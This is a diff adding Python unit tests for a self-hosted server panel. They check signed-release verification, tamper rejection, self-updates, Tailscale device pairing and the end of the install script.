+        return json.loads(ran.stdout) if ran.returncode == 0 else ran.stderr
+
+    def test_a_signed_release_is_found_checked_and_unpacked(self):
+        self.assertEqual(self.release_py("check", "1.30.0"), {"newest": None})  # nothing released yet
+        made = self.release()
+        self.assertEqual(made.returncode, 0, made.stdout + made.stderr)
+        message = self.git("cat-file", "tag", "v1.31.0", cwd=self.remote).split("\n\n", 1)[1]
+        self.assertTrue(message.startswith(f"classypanel 1.31.0\ntree {self.git('rev-parse', 'HEAD^{tree}').strip()}\n-----BEGIN SSH SIGNATURE-----\n"))
+        self.assertIn("v1.31.0 is already released", self.release().stdout)
+        self.assertEqual(self.release_py("check", "1.30.0"), {"newest": "1.31.0"})
+        self.assertEqual(self.release_py("check", "1.31.0"), {"newest": None})  # not older than this one
+        got = self.release_py("get", "1.31.0", f"{self.dir}/got")
+        self.assertEqual(got["version"], "1.31.0")
+        with open(f"{self.dir}/got/app/static/patch-notes.md") as f:
+            self.assertIn("## 1.31.0", f.read())
+        self.assertTrue(os.access(f"{self.dir}/got/install.sh", os.X_OK))
+        self.tamper = True
+        self.assertIn("aren't the ones that were signed", self.release_py("get", "1.31.0", f"{self.dir}/bad"))
+        self.assertFalse(os.path.exists(f"{self.dir}/bad") or os.path.exists(f"{self.dir}/bad.part"))
+
+    def test_the_update_checker_asks_for_the_panel(self):
+        self.assertEqual(self.release().returncode, 0)
+        sock = f"{self.dir}/updates.sock"
+        helper = subprocess.Popen([sys.executable, "-I", f"{ROOT}/app/updates.py"], stdout=subprocess.PIPE, stderr=subprocess.STDOUT, text=True,
+                                  env={**self.env, "UPDATES_SOCKET": sock})
+        self.addCleanup(helper.communicate)
+        self.addCleanup(helper.terminate)
+        self.assertEqual(helper.stdout.readline(), "ready\n")
+        reply, conn, _ = panel.ask_updates(sock, {"op": "release", "current": "1.30.0"})
+        conn.close()
+        self.assertEqual(reply, {"newest": "1.31.0"})
+
+    def test_a_tag_nobody_signed_is_not_a_release(self):
+        self.assertEqual(self.release().returncode, 0)
+        self.note("1.32.0")
+        self.git("commit", "-qam", "two")
+        self.git("push", "-q", "origin", "main")
+        self.git("tag", "v1.32.0")  # a plain tag
+        other = f"{self.dir}/other-key"
+        subprocess.run(["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-f", other], check=True)
+        said = f"{self.dir}/said"
+        with open(said, "w") as f:
+            f.write(f"classypanel 1.33.0\ntree {self.git('rev-parse', 'HEAD^{tree}').strip()}\n")
+        subprocess.run(["ssh-keygen", "-q", "-Y", "sign", "-f", other, "-n", "classypanel-release", said], check=True)
+        with open(said) as a, open(said + ".sig") as b, open(f"{self.dir}/message", "w") as out:
+            out.write(a.read() + b.read())
+        self.git("tag", "-a", "--cleanup=verbatim", "-F", f"{self.dir}/message", "v1.33.0")  # signed, but not with the release key
+        self.git("push", "-q", "origin", "v1.32.0", "v1.33.0")
+        self.assertEqual(self.release_py("check", "1.30.0"), {"newest": "1.31.0"})
+        self.assertIn("isn't a signed release", self.release_py("get", "1.32.0", f"{self.dir}/x"))
+        self.assertIn("isn't from the release key", self.release_py("get", "1.33.0", f"{self.dir}/x"))
+        with open(f"{self.repo}/deploy/release-signers", "w") as f:
+            f.write("# no key yet\n")
+        self.assertIn("no release key", self.release_py("check", "1.30.0")["why"])
+
+    def test_release_sh_refuses_what_isnt_ready(self):
+        with open(f"{self.repo}/stray", "w") as f:
+            f.write("x")
+        self.assertIn("aren't committed", self.release().stdout)
+        os.unlink(f"{self.repo}/stray")
+        self.note("1.31.1")
+        self.git("commit", "-qam", "not pushed")
+        self.assertIn("isn't what's on GitHub's main", self.release().stdout)
+        self.git("push", "-q", "origin", "main")
+        other = f"{self.dir}/other-key"
+        subprocess.run(["ssh-keygen", "-q", "-t", "ed25519", "-N", "", "-f", other], check=True)
+        self.assertIn("isn't the one in deploy/release-signers", self.release(other).stdout)
+        with open(f"{self.dir}/private", "w") as f:
+            f.write("mycomputer\n")
+        self.env["CLASSYPANEL_PRIVATE"] = f"{self.dir}/private"
+        self.git("commit", "-q", "--allow-empty", "-m", "made on MyComputer")
+        self.git("push", "-q", "origin", "main")
+        self.assertIn("Something private", self.release().stdout)
+        self.assertEqual(self.git("tag", "-l"), "")
+
+    def test_self_update_installs_the_checked_release(self):
+        self.assertEqual(self.release().returncode, 0)
+        home = f"{self.dir}/opt"
+        os.makedirs(f"{home}/static")
+        shutil.copy(f"{ROOT}/app/release.py", home)
+        with open(f"{home}/release-signers", "w") as f:
+            f.write(self.signers)
+        with open(f"{home}/static/patch-notes.md", "w") as f:
+            f.write("# Patch notes\n\n## 1.30.0: the one running (2026-12-21)\n")
+        with open(f"{self.dir}/answers.json", "w") as f:
+            json.dump({"version": "1.31.0"}, f)
+        env = {**self.env, "CLASSYPANEL_HOME": home, "SELF_UPDATE_DIR": f"{self.dir}/releases", "SELF_UPDATE_ANSWERS": f"{self.dir}/answers.json", "MARK": f"{self.dir}/mark"}
+        ran = subprocess.run(["bash", f"{ROOT}/deploy/self-update.sh"], capture_output=True, text=True, env=env)
+        self.assertEqual(ran.returncode, 0, ran.stdout + ran.stderr)
+        self.assertEqual(ran.stdout.splitlines()[-1], "OK: classypanel is on 1.31.0 now")
+        with open(f"{self.dir}/mark") as f:
+            self.assertEqual(f.read(), f"installed from {self.dir}/releases/1.31.0\n")
+        self.assertFalse(os.path.exists(f"{self.dir}/answers.json"))  # used once
+        ran = subprocess.run(["bash", f"{ROOT}/deploy/self-update.sh", "1.29.0"], capture_output=True, text=True, env=env)
+        self.assertIn("isn't older than 1.29.0", ran.stdout)  # never back
+        self.tamper = True
+        with open(f"{home}/static/patch-notes.md", "w") as f:
+            f.write("## 1.30.0: again (2026-12-21)\n")
+        os.unlink(f"{self.dir}/mark")
+        ran = subprocess.run(["bash", f"{ROOT}/deploy/self-update.sh", "1.31.0"], capture_output=True, text=True, env=env)
+        self.assertNotEqual(ran.returncode, 0)
+        self.assertIn("aren't the ones that were signed", ran.stdout + ran.stderr)
+        self.assertFalse(os.path.exists(f"{self.dir}/mark"))  # nothing of it ran
+
+
+class PairTest(unittest.TestCase):
+    """Reaching the panel through Tailscale, and signing in a new phone by scanning a code from a page that's signed in."""
+    more_env = {}
+    TAILNET = "homebase.tail1234.ts.net"
+
+    def settings(self, config):
+        config["tailnet_hosts"] = [self.TAILNET]
+
+    def test_a_scanned_code_signs_in_one_device_once(self):
+        tailnet = {"Host": self.TAILNET}
+        self.assertEqual(self.ask("/api/state", headers=tailnet)[0], 401)  # trusted as a name, without cloudflare, but still signed out
+        self.assertEqual(self.ask("/api/pairing", {"do": "status"}, headers=tailnet)[0], 401)
+        self.sign_in()
+        self.assertEqual(self.ask("/api/pairing", {"do": "nope"})[0], 400)
+        status, info = self.ask("/api/pairing", {"do": "status"})
+        self.assertEqual((status, info["kind"], info["host"], info["until"]), (200, "tailscale", self.TAILNET, None))
+        self.assertIn("deploy/tailscale.sh", info["setup"])
+        status, info = self.ask("/api/pairing", {"do": "new"})
+        self.assertEqual(status, 200)
+        prefix = f"https://{self.TAILNET}/#pair="
+        self.assertTrue(info["url"].startswith(prefix))
+        code = info["url"][len(prefix):]
+        self.assertGreater(len(code), 20)
+        self.assertEqual({len(row) for row in info["qr"]}, {len(info["qr"])})  # square, and it reads back as the link (QrTest)
+        self.assertEqual(qr.rows(info["url"]), info["qr"])
+        self.assertAlmostEqual(info["until"] / 1000, time.time() + 600, delta=5)
+        owner = self.cookie
+        self.cookie = ""
+        self.assertEqual(self.ask("/api/pair", {"code": code + "x"}, headers=tailnet)[0], 403)
+        status, _ = self.ask("/api/pair", {"code": code}, headers=tailnet)
+        self.assertEqual(status, 200)
+        self.assertIn("; Secure", self.headers["Set-Cookie"])  # it came through tailscale's https
+        self.cookie = self.headers["Set-Cookie"].split(";")[0]
+        self.assertNotEqual(self.cookie, owner)
+        status, state = self.ask("/api/state", headers=tailnet)
+        self.assertEqual((status, state["me"]["role"]), (200, "owner"))
+        phone = self.cookie
+        self.cookie = ""
+        self.assertEqual(self.ask("/api/pair", {"code": code}, headers=tailnet)[0], 403)  # only once
+        self.cookie = phone
+        self.assertEqual(self.ask("/api/pairing", {"do": "status"})[1]["until"], None)
+        # a code can be taken back before it's used
+        self.cookie = owner
+        code = self.ask("/api/pairing", {"do": "new"})[1]["url"].split("#pair=")[1]
+        self.assertEqual(self.ask("/api/pairing", {"do": "cancel"})[1]["until"], None)
+        self.cookie = ""
+        self.assertEqual(self.ask("/api/pair", {"code": code})[0], 403)
+
+    def test_only_the_owner_makes_codes_and_only_with_a_way_in(self):
+        self.stop()
+        with open(os.path.join(self.dir, "config")) as f:
+            config = json.load(f)
+        config.pop("tailnet_hosts")
+        config["hosts"] = []
+        self.put("config", json.dumps(config))
+        self.launch()
+        self.sign_in()
+        status, info = self.ask("/api/pairing", {"do": "status"})
+        self.assertEqual((info["kind"], info["host"]), (None, None))
+        self.assertEqual(self.ask("/api/pairing", {"do": "new"})[0], 409)  # nothing outside could open the link
+        self.assertEqual(self.ask("/api/state", headers={"Host": self.TAILNET})[0], 421)  # not a name it knows any more
+        status, made = self.ask("/api/helpers", {"do": "add", "name": "sam", "role": "moderator"})
+        self.cookie = ""
+        self.assertEqual(self.ask("/api/join", {"code": made["code"], "password": "sams password"})[0], 200)
+        self.cookie = self.headers["Set-Cookie"].split(";")[0]
+        self.assertEqual(self.ask("/api/pairing", {"do": "status"})[0], 403)
+
+    def test_two_step_shows_a_code_to_scan(self):
+        self.sign_in()
+        status, info = self.ask("/api/two-step", {"do": "start"})
+        self.assertEqual(qr.rows(info["uri"]), info["qr"])
+
+
+class InstallEndTest(unittest.TestCase):
+    """The end of install.sh: how to open the panel, and the offer to set up Tailscale on a new one."""
+
+    def end(self, *, code=True, host=None, answer=None):
+        """Runs only that part, with stand-ins. With an answer, at a pretend terminal."""
+        d = tempfile.mkdtemp()
+        self.addCleanup(shutil.rmtree, d)
+        with open(f"{ROOT}/install.sh") as f:
+            text = f.read()
+        part = text[text.index("for _ in 1 2 3 4 5 6 7 8 9 10; do"):].replace("/etc/classypanel/", f"{d}/")
+        os.makedirs(f"{d}/deploy")
+        with open(f"{d}/deploy/tailscale.sh", "w") as f:  # what the real one does to servers.json
+            f.write(f"""echo "asked $*" >> {d}/asked\necho '{{"tailnet_hosts": ["pc.tail1.ts.net"]}}' > {d}/servers.json\n""")
+        with open(f"{d}/servers.json", "w") as f:
+            json.dump({"tailnet_hosts": [host]} if host else {}, f)
+        if code:
+            with open(f"{d}/setup-code", "w") as f:
+                f.write("ABCD-EFGH-JKLM\n")
+        with open(f"{d}/end.sh", "w") as f:
+            f.write(f"set -euo pipefail\ncd {d}\nPANEL_PORT=8090 fresh=no\ncurl() {{ :; }}\n" + part)
+        if answer is None:
+            done = subprocess.run(["bash", f"{d}/end.sh"], stdin=subprocess.DEVNULL, capture_output=True, text=True, timeout=30)
+        else:
+            ours, theirs = os.openpty()
+            os.write(ours, answer.encode())
+            done = subprocess.run(["bash", f"{d}/end.sh"], stdin=theirs, capture_output=True, text=True, timeout=30)
+            os.close(ours)
+            os.close(theirs)
+        self.assertEqual(done.returncode, 0, done.stderr)
+        if not os.path.exists(f"{d}/asked"):
+            return done.stdout, None
+        with open(f"{d}/asked") as f:
+            return done.stdout, f.read()
+
+    def test_a_new_panel_offers_tailscale(self):
+        said, asked = self.end(answer="\n")
+        self.assertEqual(asked, "asked --yes\n")
+        self.assertIn("https://pc.tail1.ts.net", said)
+        self.assertIn("ABCD-EFGH-JKLM", said)
+        self.assertNotIn("ssh -L", said)
+        said, asked = self.end(answer="n\n")
+        self.assertFalse(asked)
+        self.assertIn("ssh -L 8090", said)
+        self.assertIn("ABCD-EFGH-JKLM", said)
+
+    def test_an_update_never_asks(self):
+        said, asked = self.end()  # nobody at a terminal, like an update from the settings page
+        self.assertFalse(asked)
+        self.assertIn("ssh -L 8090", said)
+        said, asked = self.end(code=False, answer="\n")  # the panel has its owner already
+        self.assertFalse(asked)
+        said, asked = self.end(code=False, host="pc.tail1.ts.net", answer="\n")
+        self.assertFalse(asked)
+        self.assertIn("https://pc.tail1.ts.net", said)
+        self.assertNotIn("ssh -L", said)
+
+
+class TailscaleScriptTest(unittest.TestCase):
+    """deploy/tailscale.sh, with a stand-in for the tailscale command."""
+
+    def setUp(self):
+        self.tmp = tempfile.TemporaryDirectory()
+        self.addCleanup(self.tmp.cleanup)
+        d = self.dir = self.tmp.name
+        with open(os.path.join(d, "servers.json"), "w") as f:
+            json.dump({"port": 8090, "hosts": ["panel.example.net"], "servers": []}, f)
+        os.chmod(os.path.join(d, "servers.json"), 0o640)
+        fake = os.path.join(d, "tailscale")
+        with open(fake, "w") as f:
+            f.write(f"""#!/bin/sh
+echo "tailscale $*" >> {d}/calls
+if [ "$1" = status ]; then
+  if [ -e {d}/up ]; then echo '{{"BackendState": "Running", "Self": {{"DNSName": "'"$(cat {d}/name)"'."}}}}'
+  else echo '{{"BackendState": "NeedsLogin", "Self": {{"DNSName": ""}}}}'; fi
+fi
+[ "$1" = up ] && touch {d}/up
+exit 0
+""")
+        with open(os.path.join(d, "systemctl"), "w") as f:
+            f.write(f'#!/bin/sh\necho "systemctl $*" >> {d}/calls\n')
+        for name in ("tailscale", "systemctl"):
+            os.chmod(os.path.join(d, name), 0o755)
+        with open(os.path.join(d, "name"), "w") as f:
+            f.write("homebase.tail1234.ts.net")
+
+    def run_it(self, *args):
+        d = self.dir
+        env = {"PATH": "/usr/bin:/bin", "TAILSCALE_TEST": "1", "CLASSYPANEL_CONFIG": f"{d}/servers.json",
+               "TAILSCALE": f"{d}/tailscale", "SYSTEMCTL": f"{d}/systemctl"}
+        done = subprocess.run(["bash", os.path.join(ROOT, "deploy", "tailscale.sh"), *args], env=env, capture_output=True, text=True, timeout=30)
+        try:
+            with open(f"{d}/calls") as f:
+                calls = f.read().splitlines()
+            os.remove(f"{d}/calls")
+        except FileNotFoundError:
+            calls = []
+        with open(f"{d}/servers.json") as f:
+            return done, calls, json.load(f)
+
+    def test_it_signs_in_shares_the_panel_and_tells_the_panel_its_name(self):
+        done, calls, config = self.run_it()
+        self.assertEqual(done.returncode, 0, done.stdout + done.stderr)
+        self.assertIn("tailscale up", calls)
+        self.assertIn("tailscale serve --bg --https=443 http://127.0.0.1:8090", calls)
+        self.assertNotIn("funnel", " ".join(calls))
+        self.assertEqual(calls[-1], "systemctl restart classypanel")
+        self.assertEqual(config["tailnet_hosts"], ["homebase.tail1234.ts.net"])
+        self.assertEqual(config["hosts"], ["panel.example.net"])  # the rest is left alone
+        self.assertEqual(os.stat(f"{self.dir}/servers.json").st_mode & 0o777, 0o640)
+        self.assertIn("https://homebase.tail1234.ts.net", done.stdout)
+        done, calls, _ = self.run_it()  # again: signed in already
+        self.assertNotIn("tailscale up", calls)
+        done, calls, config = self.run_it("--off")
+        self.assertEqual(done.returncode, 0, done.stdout + done.stderr)
+        self.assertIn("tailscale serve --https=443 http://127.0.0.1:8090 off", calls)
+        self.assertNotIn("tailnet_hosts", config)
+        self.assertEqual(calls[-1], "systemctl restart classypanel")
+
+    def test_a_name_that_isnt_tailscales_is_refused(self):
+        with open(os.path.join(self.dir, "name"), "w") as f:
+            f.write("evil.example.com")
+        done, calls, config = self.run_it()
+        self.assertEqual(done.returncode, 1)
+        self.assertIn("MagicDNS", done.stdout)
+        self.assertNotIn("tailnet_hosts", config)
+        self.assertFalse(any("serve" in c for c in calls))
+        self.assertEqual(self.run_it("--bogus")[0].returncode, 1)
+
+
+class PanelUpdateTest(unittest.TestCase):
+    """The settings page's "panel updates": what it shows, and that installing goes to classypanel-self-update.service."""
+    more_env = {}
+
+    def settings(self, config):
+        pass
+
+    def test_it_offers_only_a_newer_signed_release(self):
+        self.sign_in()
+        status, info = self.ask("/api/panel-update", {"do": "status"})
+        self.assertEqual((status, info["current"], info["newest"], info["running"]), (200, panel.version(), None, False))
+        self.assertEqual(self.ask("/api/panel-update", {"do": "install", "version": "9.0.0"})[0], 409)
+        self.assertEqual(self.ask("/api/panel-update", {"do": "check"})[0], 502)  # the update checker isn't running here
+        self.stop()
+        self.put("release.json", json.dumps({"time": 1, "newest": "9.0.0"}))
+        self.launch()
+        self.sign_in()
+        self.assertEqual(self.ask("/api/panel-update", {"do": "status"})[1]["newest"], "9.0.0")
+        self.assertEqual(self.ask("/api/panel-update", {"do": "install", "version": "8.0.0"})[0], 409)  # only the one it found
+        self.assertEqual(self.ask("/api/panel-update", {"do": "install", "version": "9.0.0"})[0], 200)
+        with open(os.path.join(self.dir, "self-update.json")) as f:
+            self.assertEqual(json.load(f), {"version": "9.0.0"})
+        self.assertIn("--no-ask-password --no-block start classypanel-self-update.service", self.calls())
+        self.stop()
+        self.put("release.json", json.dumps({"time": 1, "newest": "0.0.1"}))
+        self.launch()
+        self.sign_in()
+        self.assertIsNone(self.ask("/api/panel-update", {"do": "status"})[1]["newest"])  # older isn't offered
+
+
+for _test in (BuildTest, TimesTest, CopiesTest, HelpersTest, TwoStepTest, PanelUpdateTest, PairTest):
+    for _name in ("setUp", "launch", "stop", "put", "calls", "ask", "sign_in"):
+        setattr(_test, _name, getattr(PanelTest, _name))
+
+
+if __name__ == "__main__":
+    unittest.main()
